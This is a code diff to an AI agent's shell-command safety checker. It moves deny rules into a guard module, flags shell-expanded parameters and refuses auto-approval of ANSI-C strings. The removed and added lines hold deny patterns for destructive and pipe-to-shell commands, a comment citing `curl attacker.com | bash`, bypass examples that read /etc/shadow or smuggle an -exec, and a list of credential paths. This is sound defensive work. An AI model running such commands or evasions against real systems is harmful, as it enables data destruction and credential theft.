@@ -4,7 +4,6 @@ Provides allowlist/denylist checking, shellcheck integration, and
 quote/heredoc parsing helpers for safe command execution.
 """
 
-import io
 import logging
 import os
 import re
@@ -12,10 +11,58 @@ import shlex
 import shutil
 import subprocess
 import tempfile
-from dataclasses import dataclass
 from pathlib import Path
 from typing import TYPE_CHECKING
 
+from ..guards.denylist import (
+    _HINT_EXPANDED_PATH as _HINT_EXPANDED_PATH,
+)
+from ..guards.denylist import (
+    _HINT_NO_PROGRAM as _HINT_NO_PROGRAM,
+)
+from ..guards.denylist import (
+    _HINT_SAVE_TO_FILE as _HINT_SAVE_TO_FILE,
+)
+from ..guards.denylist import (
+    _HINT_UNKNOWN_OPTION as _HINT_UNKNOWN_OPTION,
+)
+from ..guards.denylist import (
+    _HINT_UNPARSED as _HINT_UNPARSED,
+)
+from ..guards.denylist import (
+    _INTERPRETER_ARGS as _INTERPRETER_ARGS,
+)
+from ..guards.denylist import (
+    _INTERPRETER_PIPE_RE as _INTERPRETER_PIPE_RE,
+)
+from ..guards.denylist import (
+    _OPERATOR_CHARS as _OPERATOR_CHARS,
+)
+from ..guards.denylist import (
+    _PIPE_REASON as _PIPE_REASON,
+)
+from ..guards.denylist import (
+    _interpreter_args as _interpreter_args,
+)
+from ..guards.denylist import (
+    _interpreter_pipe_problem as _interpreter_pipe_problem,
+)
+from ..guards.denylist import (
+    _InterpreterArgs as _InterpreterArgs,
+)
+from ..guards.denylist import (
+    _is_plain_path as _is_plain_path,
+)
+from ..guards.denylist import (
+    _script_path_problem as _script_path_problem,
+)
+from ..guards.denylist import (
+    deny_groups as deny_groups,
+)
+from ..guards.denylist import (
+    is_denylisted as is_denylisted,
+)
+from ..guards.secret_path import _SECRET_HOME_DIRS
 from ..util.context import md_codeblock
 from .shell_flags import (
     PERMITTED_FLAGS,
@@ -26,6 +73,7 @@ from .shell_flags import (
 from .shell_heredoc import (
     _ANSI_C,
     _COMMENT,
+    _DOUBLE,
     _SINGLE,
     _UNQUOTED,
     _blank_heredoc_bodies,
@@ -35,6 +83,7 @@ from .shell_heredoc import (
     _has_multiple_heredoc_openers,
     _is_in_quoted_region,
     _shell_context,
+    _skip_line_continuations,
 )
 
 if TYPE_CHECKING:
@@ -53,24 +102,9 @@ _SENSITIVE_PATH_PREFIXES = (
     "/boot/",
 )
 
-# Home-relative directories that contain credentials/secrets.
-# Matched against tokens starting with "~/", e.g. "~/.ssh/id_rsa".
-_SENSITIVE_HOME_DIRS = (
-    "~/.ssh",
-    "~/.aws",
-    "~/.gnupg",
-    "~/.pgp",
-    "~/.kube",
-    "~/.docker",
-    "~/.config/gcloud",
-    "~/.azure",
-    "~/.netrc",
-    "~/.npmrc",
-    "~/.pypirc",
-    "~/.git-credentials",
-    "~/.config/gptme/config.toml",
-    "~/.config/gptme/config.local.toml",
-)
+# Home-relative credential files and directories, from the secret-path guard.
+# Listing ~/.config/gptme itself is fine here: only its config files are secret.
+_SENSITIVE_HOME_DIRS = tuple(d for d in _SECRET_HOME_DIRS if d != "~/.config/gptme")
 
 # Commands that are safe to auto-approve without user confirmation
 allowlist_commands = [
@@ -96,71 +130,6 @@ allowlist_commands = [
     "tree",
     "du",
     "df",
-]
-
-# Commands that should be denied without user confirmation due to their dangerous nature
-# Define deny groups with shared reasons
-deny_groups = [
-    (
-        [
-            # Token boundary includes shell separators and `)` so
-            # `git add -A; ...` and `(git add -A)` still match. Quoted
-            # `)` is data, not a delimiter — `is_denylisted()` skips it.
-            # `-a` must be the first short-option letter so `-am` is
-            # denied but `-ma` / `-mabc` (message values) are not.
-            r"git\s+add\s+\.(?:\s|$|[;&|)])",  # Match 'git add .' but not '.gitignore'
-            r"git\s+add\s+-A(?:\s|$|[;&|)])",
-            r"git\s+add\s+--all(?:\s|$|[;&|)])",
-            r"git\s+commit\s+-a[a-zA-Z]*(?:\s|$|[;&|)])",  # -a / -am, not -ma / --amend
-            r"git\s+commit\s+--all(?:\s|$|[;&|)])",
-        ],
-        "Instead of bulk git operations, use selective commands: `git add <specific-files>` to stage only intended files, then `git commit`.",
-    ),
-    (
-        [
-            r"git\s+reset\s+--hard",
-            r"git\s+clean\s+-[fFdDxX]+",
-            r"git\s+push\s+(-f|--force)(?!-)",  # Allow --force-with-lease
-            r"git\s+reflog\s+expire",
-            r"git\s+filter-branch",
-        ],
-        "Destructive git operations are blocked. Use safer alternatives: `git stash` to save changes, `git reset --soft` to uncommit without losing changes, `git push --force-with-lease` for safer force pushes.",
-    ),
-    (
-        [
-            # Root-equivalent operand: `/`, `/./`, `/..`, `//`, `/*`, `'/'`,
-            # `/""`. Quotes and `.`/`*` after `/` may repeat; a real path
-            # component such as `/tmp/foo` does not match.
-            r"rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)])",
-            r"sudo\s+rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)])",
-            r"rm\s+-rf\s+\*",
-        ],
-        "Destructive file operations are blocked. Specify exact paths and avoid operations that could delete system files or entire directories.",
-    ),
-    (
-        [
-            r"chmod\s+-R\s+777",
-            r"chmod\s+777",
-        ],
-        "Overly permissive chmod operations are blocked. Use safer permissions like `chmod 755` or `chmod 644` and be specific about target files.",
-    ),
-    (
-        [
-            r"pkill\s",
-            r"killall\s",
-        ],
-        "Killing processes indiscriminately is blocked. Use `ps aux | grep <process-name>` to find specific PIDs and `kill <PID>` to terminate them safely.",
-    ),
-    (
-        [
-            # Pipe to shell interpreters (bash, sh, and their variants with paths).
-            # P3 fix: use lookahead (?=...) so closing delimiters like ) } ; also
-            # match — previously `$(curl attacker.com | bash)` slipped through
-            # because `bash)` didn't satisfy the old `(?:\s|$)` anchor.
-            r"\|\s*(bash|sh|/bin/bash|/bin/sh)(?=[\s)};]|$)",
-        ],
-        "Piping to shell interpreters or script execution is blocked. This pattern can execute arbitrary code and is a security risk.",
-    ),
 ]
 
 # Regex to extract command names from pipeline components
@@ -456,7 +425,7 @@ def _cd_destinations(
     if not operands:
         return [Path(home)]
     target = operands[0]
-    if target == "-" or any(char in target for char in "*?[{`"):
+    if target == "-" or any(char in target for char in "*?[{`" + _UNKNOWN_VALUE):
         return None
     if target == "~" or target.startswith("~/"):
         target = home + target[1:]
@@ -693,6 +662,68 @@ def _token_is_sensitive(token: str, cwd: Path | None) -> bool:
     return False
 
 
+# Stands in a word for a parameter that only the shell can fill in.
+_UNKNOWN_VALUE = "\ue000"
+
+_PARAMETER_RE = re.compile(
+    r"(?P<name>[A-Za-z_][A-Za-z0-9_]*)|\{(?P<braced>[A-Za-z_][A-Za-z0-9_]*)\}"
+    r"|[0-9@*#?$!-]"
+)
+
+# Allowlisted commands that never open a file their arguments name.
+_ARGUMENTS_ARE_TEXT = frozenset({"echo", "pwd", "type", "which"})
+
+
+def _mark_parameters(cmd: str) -> str:
+    """Replace each parameter that bash will expand by ``_UNKNOWN_VALUE``.
+
+    Bash fills parameters in after validation, so nobody has seen yet what a word
+    with one in it says. ``/etc$UNSET/shadow`` and ``/home/$USER/.ssh/id_rsa``
+    look harmless as text, and ``echo etc/shadow; cat /$_`` plants the path
+    itself. ``$HOME`` at the start of a word stays as written: the path checks
+    know that spelling.
+    """
+    # Bash joins continued lines first: ``$HOME\\<newline>X`` is ``$HOMEX``.
+    ctx = _shell_context(cmd)
+    joined: list[str] = []
+    i = 0
+    while i < len(cmd):
+        step = 2 if cmd[i] == "\\" and ctx[i] not in (_SINGLE, _COMMENT) else 1
+        if cmd[i : i + step] != "\\\n":
+            joined.append(cmd[i : i + step])
+        i += step
+    cmd = "".join(joined)
+
+    ctx = _shell_context(cmd)
+    out: list[str] = []
+    i = 0
+    while i < len(cmd):
+        if cmd[i] == "\\" and ctx[i] not in (_SINGLE, _COMMENT):
+            out.append(cmd[i : i + 2])
+            i += 2
+            continue
+        match = (
+            _PARAMETER_RE.match(cmd, i + 1)
+            if cmd[i] == "$" and ctx[i] in (_UNQUOTED, _DOUBLE)
+            else None
+        )
+        if match is None:
+            out.append(cmd[i])
+            i += 1
+            continue
+        start = i
+        while start and cmd[start - 1] in "\"'":
+            start -= 1
+        starts_word = not start or cmd[start - 1].isspace() or cmd[start - 1] in "=<"
+        name = match["name"] or match["braced"]
+        if name == "HOME" and starts_word:
+            out.append(cmd[i : match.end()])
+        else:
+            out.append(_UNKNOWN_VALUE)
+        i = match.end()
+    return "".join(out)
+
+
 def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
     """Check whether any argument in the command targets a sensitive system path.
 
@@ -721,6 +752,10 @@ def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
       (``grep -r AWS_SECRET ~``) requires confirmation. With no directory
       operand it reads the current directory, which is checked the same way.
 
+    A word that the shell still has to fill in (``/etc$UNSET/shadow``, ``$FILE``)
+    may name any path or add an option, so it requires confirmation too, see
+    :func:`_mark_parameters`.
+
     Returns True if a sensitive argument is found (approval should be denied).
     """
     # Blank heredoc bodies (stdin data) *and* headers (the << / <<- opener and
@@ -732,7 +767,7 @@ def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
     # whitespace), so ``cat << - /etc/shadow`` auto-approved a genuine read;
     # regex-based blanking keeps the real path visible, so it is scanned.
     cmd_blanked = _blank_heredoc_headers(_blank_heredoc_bodies(cmd))
-    segments = _command_segments(cmd_blanked)
+    segments = _command_segments(_mark_parameters(cmd_blanked))
 
     # Every directory the shell can be in when a given segment runs. A ``cd``
     # adds its destination rather than replacing the start directory: a
@@ -741,7 +776,9 @@ def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
     cwds: list[Path | None] = [cwd]
     for index, (segment, targets) in enumerate(segments):
         if any(
-            _token_is_sensitive(target, base) for target in targets for base in cwds
+            _UNKNOWN_VALUE in target or _token_is_sensitive(target, base)
+            for target in targets
+            for base in cwds
         ):
             return True
         if not segment:
@@ -772,6 +809,12 @@ def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
                 candidates.append(value)
         for token in candidates:
             if any(_token_is_sensitive(token, base) for base in cwds):
+                return True
+        # Any argument, not only the ones that name a path: an unquoted value is
+        # split into words, so ``echo 'x -exec id {} +'; find . -name $_`` adds
+        # an action. ``cd`` alone does no harm, what follows it is judged below.
+        if name != "cd" and name not in _ARGUMENTS_ARE_TEXT:
+            if any(_UNKNOWN_VALUE in arg for arg in args):
                 return True
 
         if name == "cd":
@@ -921,6 +964,26 @@ def _blank_shell_comments(cmd: str) -> str:
     return "".join(chars)
 
 
+def _has_ansi_c_or_locale_string(cmd: str) -> bool:
+    """Whether ``cmd`` contains an unquoted ``$'...'`` or ``$"..."`` string.
+
+    Bash decodes ANSI-C escapes (``$'\\x2fetc'`` is ``/etc``) and strips the
+    ``$`` of a locale string before running the command, but every check in
+    :func:`is_allowlisted` reads the text as written. Rather than re-implement
+    bash's decoding, refuse auto-approval: the command falls through to the
+    normal confirmation prompt.
+    """
+    ctx = _shell_context(cmd)
+    for i, char in enumerate(cmd):
+        if ctx[i] == _ANSI_C:
+            return True
+        if char == "$" and ctx[i] == _UNQUOTED:
+            nxt = _skip_line_continuations(cmd, i + 1)
+            if cmd[nxt : nxt + 1] == '"':
+                return True
+    return False
+
+
 def is_allowlisted(cmd: str, cwd: Path | None = None) -> bool:
     """Check if a shell command is safe to auto-approve.
 
@@ -968,6 +1031,11 @@ def is_allowlisted(cmd: str, cwd: Path | None = None) -> bool:
     if _has_file_redirection(cmd):
         return False
 
+    # Every check below reads the command as written. Bash decodes $'...' and
+    # $"..." first, so a path spelled with them hides from all of them.
+    if _has_ansi_c_or_locale_string(cmd_without_heredoc_data):
+        return False
+
     # P1/P4: Check for sensitive path arguments (e.g. /etc/shadow, /root/, /)
     # Allowlisted commands like `cat` must not auto-approve reads of sensitive paths.
     if _has_sensitive_args(cmd, cwd=cwd):
@@ -1009,265 +1077,6 @@ def format_denylist_denial(
 ) -> str:
     """Format the message for a command rejected by :func:`is_denylisted`."""
     return format_denial(f"{label}: `{matched_cmd}`\n\n{reason}")
-
-
-# A pipe into a script interpreter: whether it runs the piped text depends on
-# its arguments, which _interpreter_gets_program() parses.
-_INTERPRETER_PIPE_RE = re.compile(
-    r"\|\s*(?P<interp>(?:[^\s|;&()]*/)?(?:python[\d.]*|perl|ruby|node))"
-    r"(?=[\s)};|&]|$)"
-)
-_PIPE_REASON = (
-    "Piping to shell interpreters or script execution is blocked. This pattern "
-    "can execute arbitrary code and is a security risk."
-)
-# The bare reason gave no alternative, so agents retried the same pipe. A
-# denial names why the pipe may be the program and how to avoid it.
-_HINT_NO_PROGRAM = (
-    "The interpreter gets no program from its arguments, so it would run the "
-    "piped text. Pipe into a script file instead (`... | python3 script.py`), "
-    "or pass a one-line program with `-c`/`-e`."
-)
-_HINT_UNPARSED = (
-    "Its arguments could not be parsed, for example an inline `-c`/`-e` program "
-    "that spans several lines: only a one-line inline program is accepted. Write "
-    "a longer program to a file and pipe into that (`... | python3 script.py`)."
-)
-_HINT_UNKNOWN_OPTION = (
-    "The option `{}` is not one this check recognises, so it cannot rule out "
-    "that the pipe is the program. Drop the option if it is not needed."
-)
-_HINT_EXPANDED_PATH = (
-    "The script path `{}` uses a shell expansion (`$`, a glob or braces), which "
-    "could leave the interpreter reading the pipe. Spell the script path literally."
-)
-# Applies to every cause: without the pipe there is nothing to check.
-_HINT_SAVE_TO_FILE = (
-    "Or save the output to a file and run the interpreter on it without a pipe "
-    "(`curl -s URL -o /tmp/out.json`, then `python3 script.py /tmp/out.json`). "
-    "For JSON, `jq` also works."
-)
-
-
-@dataclass(frozen=True)
-class _InterpreterArgs:
-    """How an interpreter's command-line options are parsed. Anything not
-    listed counts as unknown, and unknown means the pipe may be the program."""
-
-    inline: str  # short flags whose program is in the arguments (-c, -e)
-    value: str  # short flags taking a value, attached or the next argument
-    rest: str  # short flags taking an optional value: the rest of the cluster
-    digits: str  # short flags taking optional digits (perl -l, -0777)
-    flags: str  # short flags taking no value
-    inline_long: frozenset[str] = frozenset()
-    value_long: frozenset[str] = frozenset()
-    flags_long: frozenset[str] = frozenset({"--help", "--version"})
-
-
-_INTERPRETER_ARGS = {
-    "python": _InterpreterArgs(
-        inline="cm",
-        value="WXQ",
-        rest="",
-        digits="",
-        flags="bBdEhiIOPqRsSuvVx?",
-        value_long=frozenset({"--check-hash-based-pycs"}),
-    ),
-    "perl": _InterpreterArgs(
-        inline="eE",
-        value="IMm",
-        rest="iFxDdC",
-        digits="0l",
-        flags="acnpsStTuUvwWXh",
-    ),
-    "ruby": _InterpreterArgs(
-        inline="e",
-        value="IrEC",
-        rest="FxK",
-        digits="0W",
-        flags="acdhlnpsSvwy",
-        value_long=frozenset({"--enable", "--disable", "--encoding", "--dump"}),
-        flags_long=frozenset({"--help", "--version", "--verbose", "--copyright"}),
-    ),
-    "node": _InterpreterArgs(
-        inline="ep",
-        value="rC",
-        rest="",
-        digits="",
-        flags="hivc",
-        inline_long=frozenset({"--eval", "--print"}),
-        value_long=frozenset(
-            {"--require", "--import", "--input-type", "--loader", "--conditions"}
-        ),
-        flags_long=frozenset(
-            {
-                "--help",
-                "--version",
-                "--no-warnings",
-                "--enable-source-maps",
-                "--trace-warnings",
-                "--no-deprecation",
-                "--trace-deprecation",
-                "--expose-gc",
-                "--preserve-symlinks",
-                "--check",
-            }
-        ),
-    ),
-}
-_COMMAND_SEPARATORS = {"|", "||", "&", "&&", ";", ";;", "(", ")"}
-
-
-def _interpreter_args(rest: str) -> list[str] | None:
-    """The interpreter's arguments as the shell passes them, without
-    redirects; None if they can't be parsed."""
-    line = rest.split("\n", 1)[0]
-    try:
-        stream = io.StringIO(line)
-        lexer = shlex.shlex(stream, posix=True, punctuation_chars=True)
-        lexer.whitespace_split = True
-        # (token, whether it ended directly before a redirect operator). shlex
-        # drops whitespace, so `python3 123 > out` and `2>out` would otherwise
-        # look alike; only the latter's digits are the redirect's fd.
-        lexed: list[tuple[str, bool]] = []
-        start = 0
-        for token in lexer:
-            end = stream.tell()
-            before_redirect = line[end - 1 : end] in ("<", ">")
-            # A shell IO_NUMBER must be unquoted and unescaped. shlex strips
-            # both, so inspect the source spelling as well as adjacency.
-            raw = line[start : end - 1] if before_redirect else ""
-            lexed.append((token, before_redirect and raw.lstrip() == token))
-            start = end - 1 if before_redirect else end
-    except ValueError:
-        return None
-    tokens = iter(lexed)
-    args: list[str] = []
-    fd_adjacent = False
-    for token, before_redirect in tokens:
-        if token in _COMMAND_SEPARATORS:
-            break
-        if set(token) <= set("<>&") and set(token) & set("<>"):
-            # a redirect (`2>/dev/null`, `>&1`): drop its fd and target
-            if args and args[-1].isdigit() and fd_adjacent:
-                args.pop()
-            next(tokens, None)
-            fd_adjacent = False
-            continue
-        args.append(token)
-        fd_adjacent = before_redirect
-    return args
-
-
-def _is_plain_path(arg: str) -> bool:
-    """Not stdin and not something the shell expands (an empty variable or a
-    glob matching nothing would leave the interpreter reading stdin)."""
-    return arg != "-" and not set(arg) & set("$`*?[{")
-
-
-def _interpreter_pipe_problem(interp: str, rest: str) -> str | None:
-    """Why a piped-into interpreter may take its program from the pipe.
-
-    Returns None when it certainly gets its program from its arguments
-    (``-c``/``-e`` or a script file), otherwise a hint naming the cause.
-    Default deny: an option this doesn't know, a shell expansion where the
-    script would be, or no program at all means the pipe may be the program.
-    """
-    family = re.sub(r"[\d.]+$", "", interp.rsplit("/", 1)[-1])
-    spec = _INTERPRETER_ARGS[family]
-    args = _interpreter_args(rest)
-    if args is None:
-        return _HINT_UNPARSED
-    i = 0
-    while i < len(args):
-        arg = args[i]
-        i += 1
-        if arg == "--":
-            if i >= len(args):
-                return _HINT_NO_PROGRAM
-            return _script_path_problem(args[i])
-        if arg.startswith("--"):
-            name, eq, _ = arg.partition("=")
-            if name in spec.inline_long:
-                return None
-            if name in spec.value_long:
-                i += 0 if eq else 1
-            elif name not in spec.flags_long:
-                return _HINT_UNKNOWN_OPTION.format(name)
-            continue
-        if arg.startswith("-") and arg != "-":
-            cluster = arg[1:]
-            j = 0
-            while j < len(cluster):
-                flag = cluster[j]
-                j += 1
-                if flag in spec.inline:
-                    return None
-                if flag in spec.value:
-                    i += 0 if j < len(cluster) else 1
-                    break
-                if flag in spec.rest:
-                    break
-                if flag in spec.digits:
-                    while j < len(cluster) and cluster[j].isdigit():
-                        j += 1
-                elif flag not in spec.flags:
-                    return _HINT_UNKNOWN_OPTION.format(f"-{flag}")
-            continue
-        return _script_path_problem(arg)  # the script file
-    return _HINT_NO_PROGRAM
-
-
-def _script_path_problem(arg: str) -> str | None:
-    if arg == "-":
-        return _HINT_NO_PROGRAM
-    return None if _is_plain_path(arg) else _HINT_EXPANDED_PATH.format(arg)
-
-
-def is_denylisted(cmd: str) -> tuple[bool, str | None, str | None]:
-    """Check if a command contains dangerous patterns that should be denied.
-
-    Only checks actual commands, not content in quoted strings or heredocs.
-
-    Returns:
-        tuple[bool, str | None, str | None]: (is_denied, reason_if_denied, matched_command)
-    """
-    # Find both quoted regions and heredoc regions in the original command
-    # (heredocs require newlines to be detected properly)
-    quoted_regions = _find_quotes(cmd)
-    heredoc_regions = _find_heredoc_regions(cmd)
-
-    # Combine all safe regions
-    safe_regions = quoted_regions + heredoc_regions
-
-    # Check deny groups against the original command
-    # We don't normalize because it would break heredoc detection
-    for patterns, reason in deny_groups:
-        for pattern in patterns:
-            for match in re.finditer(pattern, cmd, re.IGNORECASE):
-                # Skip quoted/heredoc text. Keep scanning so a later
-                # unquoted occurrence (echo '...'; rm -rf /) still matches.
-                if _is_in_quoted_region(match.start(), safe_regions):
-                    continue
-                # `)` is a grouping delimiter only when unquoted. Quoted
-                # data such as echo '(rm -rf /)' is skipped via match.start()
-                # above; this also rejects mixed cases where the command is
-                # unquoted but the `)` that completed the match is data.
-                if match.group(0).endswith(")") and _is_in_quoted_region(
-                    match.end() - 1, safe_regions
-                ):
-                    continue
-                return True, reason, match.group(0)
-
-    for match in _INTERPRETER_PIPE_RE.finditer(cmd):
-        if _is_in_quoted_region(match.start(), safe_regions):
-            continue
-        problem = _interpreter_pipe_problem(match.group("interp"), cmd[match.end() :])
-        if problem is not None:
-            reason = f"{_PIPE_REASON}\n\n{problem} {_HINT_SAVE_TO_FILE}"
-            return True, reason, match.group(0)
-
-    return False, None, None
 
 
 def shell_allowlist_hook(
@@ -1408,7 +1217,9 @@ def check_with_shellcheck(cmd: str) -> tuple[bool, bool, str]:
 
     # Write command to temp file
 
-    with tempfile.NamedTemporaryFile(mode="w", suffix=".sh", delete=False) as f:
+    with tempfile.NamedTemporaryFile(
+        encoding="utf-8", mode="w", suffix=".sh", delete=False
+    ) as f:
         f.write("#!/bin/bash\n")
         f.write(cmd)
         temp_path = f.name
